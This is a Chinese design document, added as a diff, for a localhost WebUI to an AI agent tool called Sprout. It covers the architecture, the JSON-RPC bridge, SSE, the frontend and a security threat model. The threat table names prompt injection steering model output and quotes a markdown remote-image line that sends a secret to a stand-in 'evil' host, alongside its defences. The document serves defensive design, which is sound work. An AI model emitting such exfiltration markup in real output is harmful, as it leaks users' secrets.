@@ -1,0 +1,335 @@
+# M4：WebUI（设计）
+
+状态：设计稿，尚未实现。实现前以本文为准，实现中有出入时同步改本文。
+
+`sprout web` 在本机起一个 HTTP 服务，浏览器打开就能用 Sprout：对话、看工具与子代理进度、管理会话、切换模型和思考档位。
+它和 TUI、`sprout run`、`sprout serve` 一样，只是内核的又一个外壳，共用同一套装配、工具、会话记录和配置。
+
+## 1. 目标与范围
+
+M4 做：
+
+- 对话：发送（文字 + 图片，支持粘贴与拖拽）、取消、流式正文与思维链、工具卡片、子代理与后台任务卡片、每轮统计。
+- 会话：新建、列表（搜索、重命名、删除）、恢复、会话树（切换分支、改问某一轮）、手动压缩。
+- 模型与思考档位：列表与切换，和 TUI 的 `/model`、`/effort` 是同一套实现。
+- MCP 的 elicitation 表单与 sampling 确认框。
+- 排队：生成中提交的消息排队，当前这批工具执行完后交给模型（与 TUI 一致）。
+- 多个标签页同时打开时看到的是同一个会话、同一份进度。
+- 前端打包进 `sprout` 可执行文件，不需要另装任何东西；Termux 上用手机浏览器打开 `127.0.0.1` 也能用。
+
+M4 不做（之后要做需要另行确认）：
+
+- 网页终端、文件浏览与编辑。
+- 同一进程里并行跑多个会话（见 §9）。
+- `/mcp`、`/skills`、`/tools` 这类配置面板：`sprout serve` 目前没有对应的方法，先在 TUI 里操作。
+- 用户账号、HTTPS、公网访问。
+- 权限模块（审批流）：仍按 `AGENTS.md`，默认完全权限。
+
+## 2. 技术选型
+
+| 部分 | 选择 |
+| --- | --- |
+| 前端 | React + Vite + TypeScript，包管理用 pnpm，样式用 CSS Modules，HTTP 请求用 axios |
+| 后端 | Go 标准库 `net/http`，不引入 Web 框架 |
+| 状态存储 | 不新增数据库；会话仍是 JSONL，界面偏好存在浏览器 `localStorage` |
+
+### 2.1 为什么不用 Gin
+
+Go 1.22 起 `http.ServeMux` 支持按方法和路径参数路由（`mux.HandleFunc("POST /api/rpc", h)`、`r.PathValue("id")`），
+WebUI 后端需要的其余部分（JSON 编解码、恢复 panic、访问日志、单页应用回退、SSE 刷新）都是几行到十几行的标准库代码。
+
+WebUI 的接口很少：业务方法全部复用 `sprout serve` 的 JSON-RPC（§4），HTTP 层只有 4 个端点加静态文件（§5.1）。
+Gin 的路由组、参数绑定和校验在这里用不上，却会在 `go.mod` 里带进二十多个间接依赖
+（以前的 sproutai-web 项目就是 sonic、validator、go-toml、protobuf、ugorji 等），
+按 `AGENTS.md`「架构边界」的依赖成本规则不划算。
+
+### 2.2 为什么不用 SQLite
+
+- `AGENTS.md` 的硬约束：不引入 SQLite 驱动。纯 Go 的 `modernc.org/sqlite` 能在 Termux 上编译，但同样在禁止之列，而且体积和编译时间都很可观。
+- 需要存的东西用不上数据库：会话已经是 JSONL，列表、搜索、重命名、删除、会话树都有现成实现；
+  以前的 sproutai-web 里 SQLite 只有两张键值表，存头像地址和置顶会话。
+- 界面偏好（主题、侧栏开合、思维链默认展开）是每个浏览器自己的，放 `localStorage`。
+  以后确实需要跨设备共享的设置，再加一个数据目录里的 `webui.jsonc`，走 `config` 包现有的 JSONC 读写。
+
+### 2.3 axios 的用法
+
+axios 只用于 `POST /api/rpc`（统一的实例，带上 §6 要求的请求头）。事件流用浏览器的 `EventSource` 接 SSE，不经过 axios。
+
+## 3. 架构
+
+```
+浏览器（多个标签页）
+   │  POST /api/rpc   （JSON-RPC 请求、对服务端请求的回答）
+   │  GET  /api/events（SSE：通知、服务端请求、快照）
+   ▼
+internal/webui ── 鉴权与来源检查 ── bridge（按行收发 JSON-RPC） ──┐
+                                                                  │ io.Pipe，两个方向各一条
+cmd/sprout/web.go ─ 装配 app ─ rpc.Server（与 sprout serve 同一个） ┘
+                                    │
+                                 内核（agent、会话记录、MCP …）
+```
+
+- **一个进程一个运行时**：`sprout web` 像 `sprout serve` 一样装配一个 app，在一对 `io.Pipe` 上跑一个 `rpc.Server`。
+  WebUI 不重新实现任何业务逻辑，`docs/rpc.md` 就是它的接口文档。
+- **`internal/webui` 只懂 JSON-RPC 的行**：它不 import 内核和 `internal/rpc`，只读写按行分隔的 JSON-RPC 消息，加上鉴权、SSE 和静态文件。
+  所以以后要换成「每个会话起一个 `sprout serve` 子进程」（§9），只需要把管道换成子进程的 stdin / stdout，bridge 不用改。
+  这也符合 README 里「WebUI 优先通过 RPC 接入内核」的原则。
+- **所有标签页共用一个 `rpc.Server`**：同一时刻只有一个活动会话、最多一轮在进行，和 TUI 一样。任何标签页都能发起操作，
+  事件广播给所有标签页；一轮进行中另一个标签页再 `turn/start` 照常得到 `-32001`，界面提示「正在进行」并提供排队。
+
+### 3.1 bridge
+
+bridge 是 `internal/webui` 的核心，职责：
+
+1. **请求关联**：浏览器 `POST` 来的请求，bridge 把 `id` 改写成自己的 `web-N` 再写进管道，等到同一 `id` 的响应后改回原 `id` 作为 HTTP 响应返回。
+   这样不同标签页各自从 1 编号也不会冲突。`session/compact` 这种结束后才回响应的方法，HTTP 请求就一直等着，客户端不设超时。
+2. **广播**：管道里读到的通知（`event`、`notice`）和服务端请求（`mcp/elicit`、`mcp/sample`）发给所有 SSE 连接，每条带一个递增的序号。
+3. **服务端请求**：回答由某个标签页 `POST` 回来（只有 `result` / `error`、没有 `method`），bridge 原样写进管道，`rpc.Server` 按 `id` 对应；
+   先到的回答生效，后到的被 `rpc.Server` 丢弃。bridge 随后广播一条 `resolved {id}`，其他标签页关掉对应的表单。
+   没有标签页连着时请求照样等着，快照里带上它，重新打开页面就能回答；不想回答可以取消这一轮。
+4. **能力声明**：bridge 启动时自己发一次 `initialize`，声明 `{elicitation: true, sampling: true}`。浏览器发来的 `initialize`
+   bridge 会把 `capabilities` 改写成同样的值再转发，避免某个标签页把能力关掉、让其他标签页收不到表单。
+5. **快照**（§4.3）：维护当前会话的历史事件和这一轮已经推送过的事件，新标签页或断线重连时一次性发给它。
+
+### 3.2 前端打包
+
+- 前端源码在仓库根的 `web/`（独立的 pnpm 项目），`vite build` 输出到 `internal/webui/dist/`，用 `go:embed` 嵌进可执行文件。
+- `internal/webui/dist/` 里只提交一个 `placeholder.html`，其余构建产物在 `.gitignore` 里。
+  没有构建前端时 `go build ./...` 照样成功，`sprout web` 打开后显示占位页，说明这是没带前端的开发构建、怎么构建。
+  这样 Go 侧的构建、测试、交叉编译和 `go install` 都不依赖 Node。
+- 发布时 `tools/release` 先跑 `pnpm --dir web install --frozen-lockfile` 和 `pnpm --dir web build`，再交叉编译；没有 pnpm 时报错停下（可用 `-web=false` 跳过，只在明确不要前端时用）。
+- 不嵌字体，用系统字体栈（中文回退到系统自带的黑体 / 苹方 / 思源）。前端产物目标：未压缩不超过 1.5 MB。
+  sproutai-web 的 13 MB 静态资源里 11 MB 是字体，`sprout` 现在约 27 MB，不值得为字体多出四成。
+
+## 4. 协议
+
+浏览器和服务端之间说的就是 `docs/rpc.md` 的 JSON-RPC，只是换了传输（§5）。为 WebUI 需要给 `sprout serve` 补三处，
+它们对编辑器插件等其他客户端同样有用，改完同步更新 `docs/rpc.md`：
+
+### 4.1 `turn/start` 接受图片数据
+
+浏览器拿不到本地路径，`images[]` 的每一项除了现有的 `{path}`，也可以是 `{data, mediaType?, name?}`：`data` 是 base64（不含 `data:` 前缀），
+`mediaType` 缺省时按内容嗅探，`name` 只用于展示。之后走同一套 `media` 处理：嗅探类型、超限自动缩放、读不了时整个请求返回 `-32602`。
+单张图片解码前不超过 20 MB，超过直接拒绝，不去缩放。
+
+### 4.2 `turn/queue`：排队
+
+`turn/queue {text, images?}`（参数同 `turn/start`）在一轮进行中把输入排进队列，结果是 `{queued}`（队列里现在有几条）。规则和 TUI 一致：
+
+- 内核在当前这批工具执行完后取走全部排队输入（`Input.Queued`），每条推一个 `user.queued` 事件；模型给最终答案时还没被取走的，
+  在这一轮的 `turn.finished` 之后由服务端按顺序作为新的一轮自动开始（各自有 `turn.started` 和新的轮号）。
+- 空闲时调用返回 `-32602`，提示直接用 `turn/start`。`turn/cancel` 不清空队列：取消的是这一轮的回答，不是这些提问。
+- `turn/unqueue` 清空队列，结果是 `{removed}`。
+- 队列变化推一个 `queue` 通知 `{items: [{text, images}]}`（`images` 只有 `name`、`mediaType`、`bytes`，不带 base64），所有标签页据此显示排队条。
+
+### 4.3 `session/current` 与快照
+
+`session/current` 返回当前会话 `{id, path, turns, events}`，`events` 与 `session/resume` 相同（按会话文件重放，不带 `turn`）。
+只在空闲时可调，忙碌时返回 `-32001`；还没有任何提问时 `events` 为空数组。
+
+bridge 用它维护快照：
+
+- **历史**：启动时、以及每次服务端回到空闲（收到 `turn.finished`，或 `session/new`、`session/resume`、`session/navigate`、`session/compact`、`model/switch` 的响应之后），
+  bridge 调一次 `session/current`，把结果存为历史。以会话文件为准，和 `/resume` 看到的一模一样。
+  这次调用撞上新的一轮（返回 `-32001`，比如排队的输入已经自动开始）时，保留旧历史，暂存的事件也不清，等下一次空闲再刷新，快照仍然完整。
+- **这一轮**：忙碌期间推送的 `event` 通知按顺序暂存；同一次模型调用的 `message.delta` / `reasoning.delta` 在它的 `message.completed` 到达后丢掉，只留完整消息，暂存不会无限增长。
+- **其他状态**：`initialize` 的结果（刷新历史时一并重新调用，模型、档位、工具列表变了也能跟上）、排队内容、还没被回答的服务端请求。
+
+新标签页连上 SSE 时，第一条消息就是 `snapshot {seq, info, history, live, queue, requests}`，前端先用同一个 reducer（§7.2）依次应用 `history` 与 `live`，
+再接着处理之后的实时消息。断线重连时浏览器会带上 `Last-Event-ID`：缺的消息还在 bridge 的环形缓冲里（最近 2000 条）就只补发缺的，
+否则重新发一份快照，前端整体重建。
+
+### 4.4 SSE 消息
+
+`GET /api/events` 的每条消息都是 `id: <seq>`、`event: <类型>`、`data: <JSON>`：
+
+| event | data |
+| --- | --- |
+| `snapshot` | 见 §4.3 |
+| `rpc` | 管道里读到的一条通知或服务端请求，原样转发（`{"jsonrpc":"2.0","method":"event","params":{…}}` 等） |
+| `resolved` | `{id}`：某个服务端请求已经被回答，其他标签页关掉对应的表单 |
+| `ping` | `{}`，每 20 秒一次，防止中间代理断开空闲连接 |
+
+## 5. 命令行与 HTTP
+
+```
+sprout web [--data-dir DIR] [--addr 127.0.0.1:3939] [--open] [-c | --resume ID] [--effort 档位] [--allow-origin URL]
+```
+
+- 默认监听 `127.0.0.1:3939`。端口被占用时报错退出并提示用 `--addr` 换端口，不自动换（书签和已打开的页面会对不上）。
+- 启动后在终端打印带令牌的地址（§6），`--open` 时顺便用 `platform.OpenURL` 打开浏览器。
+- `-c` / `--resume` / `--effort` 与 `sprout serve` 相同。
+- Ctrl+C 退出：取消进行中的一轮，最多等 5 秒让会话记录写完，关闭所有 SSE 连接，退出码 130。
+- 日志照旧写数据目录的 `logs/`；终端只打印地址、监听失败这类启动信息，以及每次有新标签页通过鉴权（便于发现异常访问）。
+
+### 5.1 端点
+
+| 方法与路径 | 作用 |
+| --- | --- |
+| `GET /auth?token=…` | 校验令牌，种下 Cookie，`303` 跳到 `/`（地址栏里就不再留着令牌） |
+| `POST /api/rpc` | 请求体是一条 JSON-RPC 消息。是请求时，HTTP 响应体就是它的 JSON-RPC 响应（HTTP 状态总是 200，错误在 `error` 里）；是通知或对服务端请求的回答时返回 `202`，没有响应体 |
+| `GET /api/events` | SSE，见 §4.4 |
+| `GET /api/files/{path…}` | 会话里的图片（用户附图、工具结果图片），`path` 是事件里的 `images[].path`，相对会话文件所在目录 |
+| 其他 `GET` | 前端静态文件；找不到的路径返回 `index.html`（单页应用路由） |
+
+- `/api/files` 只允许读数据目录 `sessions/` 下 `*.images/` 目录里的文件：路径按 `filepath` 清理后必须仍在其中，不跟随符号链接，
+  按扩展名只放行图片类型，响应带 `X-Content-Type-Options: nosniff`。
+- 静态文件：带哈希的 `assets/*` 设 `Cache-Control: public, max-age=31536000, immutable`，`index.html` 设 `no-cache`，升级后刷新即可拿到新前端。
+- `POST /api/rpc` 的请求体上限 32 MB（够放几张图片的 base64），超过返回 `413`。
+
+## 6. 安全
+
+Sprout 默认完全权限：能调 WebUI 接口的人就能让模型执行任意命令、读写任意文件。所以 WebUI 的接口按「远程执行入口」来防，
+不按普通网页来防。sproutai-web 同时具备监听 `0.0.0.0`、CORS 设成 `*`、WebSocket 不校验 `Origin`、没有鉴权、有执行命令的接口这几个条件，
+等于把 shell 开放给了同一局域网的设备和浏览器里打开的任何网页，这些都不能照搬。
+
+### 6.1 威胁与对策
+
+| 威胁 | 对策 |
+| --- | --- |
+| 同一局域网的其他设备直接访问 | 默认只监听 `127.0.0.1`；所有 `/api/*` 都要令牌 |
+| 本机其他用户或程序访问端口 | 令牌：每次启动用 `crypto/rand` 生成 32 字节随机值，只打印在启动它的终端里，不写日志、不落盘 |
+| 浏览器里打开的恶意网页跨站调用（CSRF） | Cookie 设 `SameSite=Strict`；`POST` 必须带 `Origin` 且与请求的 `Host` 同源（`Origin == "http://" + Host`），还必须带自定义头 `X-Sprout: 1`（跨站请求带自定义头需要预检，而服务端不回任何 CORS 头，预检必然失败） |
+| DNS 重绑定（恶意域名解析到 127.0.0.1） | 所有请求校验 `Host`：只接受监听地址本身、`localhost:<端口>`、`127.0.0.1:<端口>`、`[::1]:<端口>`；不对的直接 `421` |
+| 读取 SSE 事件流 | `/api/events` 同样要 Cookie 和 `Host` 校验；`EventSource` 是同源请求，Cookie 自动带上 |
+| 模型输出里的 HTML / 脚本（提示注入可以控制模型输出） | Markdown 渲染关掉原始 HTML，结果再过一遍 DOMPurify；链接加 `rel="noopener noreferrer"`、`target="_blank"` |
+| 用远程图片把数据带出去（`![](https://evil/?q=密钥)`） | 回答里的远程图片不自动加载，渲染成可点击的链接；只显示 `/api/files` 下的会话图片。CSP 的 `img-src` 也不放行外部地址，渲染层漏掉时浏览器同样拦下 |
+| 读会话目录以外的文件 | `/api/files` 的路径限制（§5.1） |
+| 页面被别的网站嵌进 iframe 诱导点击 | 所有响应带 `X-Frame-Options: DENY` 与 CSP `frame-ancestors 'none'` |
+
+另外：
+
+- 令牌比较用 `subtle.ConstantTimeCompare`。Cookie 名 `sprout_session`，`HttpOnly`、`Path=/`，监听在回环地址上时不设 `Secure`（没有 HTTPS）。
+- CSP：`default-src 'self'; img-src 'self' data: blob:; style-src 'self' 'unsafe-inline'; connect-src 'self'; frame-ancestors 'none'`。前端不内联脚本。
+- 不提供 CORS。开发时 Vite 跑在另一个端口、把 `/api` 代理到 Go 服务，用 `--allow-origin http://localhost:5173` 显式放行这一个来源：
+  它的 `Origin` 和 `Host` 加进白名单，令牌照样要。对浏览器来说请求是发给 Vite 的同源请求，所以仍然不需要 CORS。
+
+### 6.2 局域网访问
+
+`--addr 0.0.0.0:3939` 或具体网卡地址时，启动会在终端打印醒目的警告：局域网内拿到令牌的人可以在这台机器上执行任意命令，且没有 HTTPS，令牌可能被同网段的人截获。
+令牌、来源、`Host` 校验照旧生效（`Host` 额外接受监听的地址；监听 `0.0.0.0` 时接受本机各网卡的地址）。M4 不做 HTTPS，需要远程访问时建议走 SSH 端口转发（`ssh -L 3939:127.0.0.1:3939`）。
+
+## 7. 前端
+
+### 7.1 目录
+
+```
+web/
+  package.json          # "packageManager": "pnpm@…" 锁定版本；pnpm-lock.yaml 随仓库提交
+  vite.config.ts        # build.outDir = ../internal/webui/dist；开发时把 /api 与 /auth 代理到 127.0.0.1:3939
+  src/
+    protocol/           # docs/rpc.md 的 TypeScript 类型：方法参数与结果、event 的各个 kind、服务端请求
+    api/                # axios 实例（同源、带 X-Sprout 头）与按方法封装的 rpc 调用；EventSource 连接与重连
+    state/              # reducer：快照与事件 → 界面状态；按连接、对话、会话列表拆成几个 Context
+    components/
+      transcript/       # 用户消息、回答（Markdown）、思维链、工具卡片、子代理卡片、后台任务、提示与报错、每轮统计
+      composer/         # 输入框、图片粘贴与拖拽、斜杠命令菜单、排队条、发送与取消
+      sidebar/          # 会话列表（搜索、重命名、删除）、会话树
+      status/           # 模型与思考档位切换、token、花费、上下文占用、运行阶段
+      dialogs/          # elicitation 表单、sampling 确认、压缩
+    styles/             # CSS 变量（浅色 / 深色）、全局重置；组件样式都用 *.module.css
+```
+
+依赖控制在：react、react-dom、axios、marked、DOMPurify、highlight.js（只注册常用语言）。开发依赖：vite、typescript、@vitejs/plugin-react、vitest。
+不引入 UI 组件库和 CSS 框架；不用路由库，单页里只有对话一个视图，设置类内容用面板。
+
+### 7.2 状态：一个 reducer 管全部事件
+
+前端最容易出问题的地方是「实时收到的事件」和「重新加载出来的历史」对不上。sproutai-web 的 `ChatContext.tsx` 有 2240 行、26 个 `useState`，
+其中大量代码是在两者之间去重、补齐、修补孤立片段。Sprout 不需要这些：
+
+- 事件有明确的顺序保证（`docs/events.md` §3），`session/current` / `session/resume` 重放出的也是同一种事件。
+- 所以前端只有一个纯函数 `reduce(state, wireEvent) → state`，实时事件和历史事件都走它，和 TUI 的 `replay` 复用 `onEvent` 是同一个思路。
+  切换会话、导航到分支、收到新快照时，从空状态开始把 `events` 依次喂进去。
+- reducer 不发请求、不碰 DOM，用 vitest 拿真实的事件序列（从 `sprout serve` 录下来的 JSON 行）做快照测试。
+- 流式增量直接改当前那条回答，渲染时 Markdown 按段缓存，只重渲染变动的最后一段。
+
+各类事件在界面上的对应，以 TUI 为准：
+
+| 事件 | 界面 |
+| --- | --- |
+| `turn.started` / `user.queued` | 用户消息；排队中的消息显示在输入框上方的排队条里，被取走后移进对话 |
+| `reasoning.delta` / `message.delta` / `message.completed` | 思维链（默认折叠，显示耗时与 token）与回答 |
+| `tool.requested` / `tool.finished` | 工具卡片：`name(参数摘要)`、状态、耗时、输出预览，点击展开全文 |
+| `tool.finished` 的 `background` / `background.finished` | 卡片显示「后台运行中」，结束后换成结果，对话末尾补一行说明 |
+| `subagent` | 挂在对应 `agent` 卡片下：工具调用列表与用量 |
+| `usage` | 状态栏的 token、花费、上下文占用；子代理的用量只计花费 |
+| `retrying` / `compacted` / `interrupted` / `error` | 提示行（黄 / 灰 / 红） |
+| `turn.finished` | 结束本轮，显示每轮统计（耗时、首字、速度、token） |
+
+### 7.3 观感
+
+参照 opencode 的界面：深色优先、等宽与正文字体分开、信息密度高但不挤。工具卡片、思维链、子代理卡片与 TUI 的说法保持一致（「后台运行中…」「等待 N 个后台任务」），
+同一个用户在两种界面之间切换不需要重新认字。手机宽度下侧栏收成抽屉，输入框固定在底部。
+
+### 7.4 开发流程
+
+```bash
+go run ./cmd/sprout web --data-dir ./data/.sprout --allow-origin http://localhost:5173   # 后端
+pnpm --dir web dev                                                                          # 前端，打开终端里打印的地址，把端口换成 5173
+```
+
+`pnpm --dir web build` 后 `go build ./cmd/sprout` 就带上新前端。
+
+## 8. 后端代码与测试
+
+```
+internal/webui/
+  server.go     # ServeMux、中间件（Host 校验、鉴权、来源检查、请求体上限、recover、安全响应头）
+  auth.go       # 令牌、/auth、Cookie
+  bridge.go     # JSON-RPC 行的收发、id 改写与关联、广播、服务端请求、快照、环形缓冲
+  sse.go        # /api/events
+  files.go      # /api/files
+  static.go     # go:embed dist、单页应用回退、缓存头
+  dist/         # 前端构建产物（只提交 placeholder.html）
+cmd/sprout/web.go   # sprout web：装配 app，在 io.Pipe 上跑 rpc.Server，再启动 webui
+```
+
+- `internal/webui` 只依赖标准库，不 import `internal/agent`、`internal/rpc`；它需要的会话目录路径由 `cmd/sprout` 传入。
+- `internal/rpc` 的三处补充（§4）各自补测试，并同步 `docs/rpc.md`。排队的实现复用 TUI 的规则，取走时机由内核的 `Input.Queued` 决定，服务端只保管队列。
+- 测试用 `httptest` 和替身 bridge 两端，不打真实模型：
+  - 鉴权：没有 Cookie、令牌不对、`Host` 不对、`Origin` 不对、缺 `X-Sprout` 头分别被拒；`/auth` 种 Cookie 后能访问。
+  - bridge：并发的多个 `POST` 各自拿到自己的响应（id 改写正确）；通知广播给所有 SSE 连接；服务端请求被一个标签页回答后其他标签页收到 `resolved`。
+  - 快照：一轮进行中新连上的 SSE 先收到快照，快照 + 之后的实时消息 = 从头看到的完整事件；`Last-Event-ID` 在缓冲内只补发缺的，超出时重发快照。
+  - `/api/files`：`..`、绝对路径、符号链接、`sessions/` 以外、非图片扩展名都被拒。
+  - 静态文件：没有构建前端时返回占位页；单页应用回退不吞掉 `/api/*` 的 404。
+- 前端：vitest 测 reducer 与 Markdown 净化（`<script>`、`onerror`、`javascript:` 链接、远程图片）。
+- CI 增加一个 job：`pnpm --dir web install --frozen-lockfile`、`pnpm --dir web test`、`pnpm --dir web build`。Go 的三平台 job 不需要 Node。
+
+## 9. 已知限制与以后
+
+- **一个进程只有一个活动会话**：所有标签页看到同一个会话，不能一个标签页在 A 会话里跑、另一个同时在 B 会话里跑。
+  要并行，可以在 bridge 后面按会话起多个 `sprout serve` 子进程（§3 的分层就是为这个留的），届时再设计会话与标签页的对应、MCP 连接是否共享。
+- **没有配置面板**：MCP、技能、工具的开关仍在 TUI 或配置文件里改；要做需要先给 `sprout serve` 加方法。
+- **没有 HTTPS 与多用户**：只面向本机或可信局域网。
+- **快照按会话文件重放**：新标签页里看到的历史和 `/resume` 一样，看不到子代理的中间过程（只有报告与用量），这一点和 TUI 恢复会话相同。
+- **每轮结束读一次会话文件**：会话很长（几十 MB）时会有可感知的延迟。真遇到再改成增量维护。
+
+## 10. 实现顺序
+
+1. `internal/rpc` 的三处补充（图片数据、`turn/queue` / `turn/unqueue`、`session/current`）及测试、文档。
+2. `internal/webui` 后端：鉴权与校验、bridge、SSE、静态文件占位页、`/api/files`；`sprout web` 命令。用 `curl` 能走通对话。
+3. 前端骨架：pnpm 项目、协议类型、axios 与 SSE 连接、reducer 与快照、对话区与输入框，能完整聊一轮。
+4. 工具卡片、子代理与后台任务、思维链、Markdown 与代码高亮、图片粘贴拖拽、每轮统计。
+5. 会话侧栏与会话树、模型与思考档位、压缩、排队条、elicitation / sampling 对话框。
+6. `tools/release` 与 CI 接入前端构建，`README.md`、`docs/cli.md`、`TODOS.md` 同步。
+
+每一步单独提交，跑通 `go build` / `go test` / `go vet`（有前端改动时再加 `pnpm --dir web test` 与 `build`）。
+
+## 11. 从 sproutai-web 借鉴的
+
+| 借鉴 | 怎么用到 Sprout |
+| --- | --- |
+| 后端把 agent 事件用 SSE 广播给所有标签页，中途连上时补发这一轮已有的事件 | bridge 的广播与快照（§3.1、§4.3），改成以会话文件为准的历史 + 本轮暂存 |
+| `go:embed` 把前端打进可执行文件 | §3.2，另加没构建时的占位页；开发时改用 Vite 代理（§7.4），不读磁盘上的 dist |
+| 排队条、运行阶段提示、斜杠命令菜单、会话列表、导出菜单、连续工具调用折叠 | §7 的组件，按 Sprout 的事件重写，不搬代码 |
+| React + Vite + TypeScript + CSS Modules，marked + highlight.js | 同一套技术栈，另加 DOMPurify 与远程图片拦截 |
+
+不借鉴的：Gin 与 SQLite（§2）、`0.0.0.0` + CORS `*` + 不校验来源（§6）、嵌入字体（§3.2）、网页终端（§1）、一个巨大的 Context 加去重修补（§7.2），
+以及 pi 特有的 extension UI、steer / follow-up 区分、agent profiles（Sprout 对应的是排队和子代理类型）。
+
+## 12. 待确认
+
+- 默认端口 `3939` 是否合适。
+- `turn/queue` 放进 M4 第一版，还是先只做「生成中禁止发送」。
+- 是否需要局域网访问（§6.2）；不需要的话可以只允许回环地址，`--addr` 也只接受回环地址。
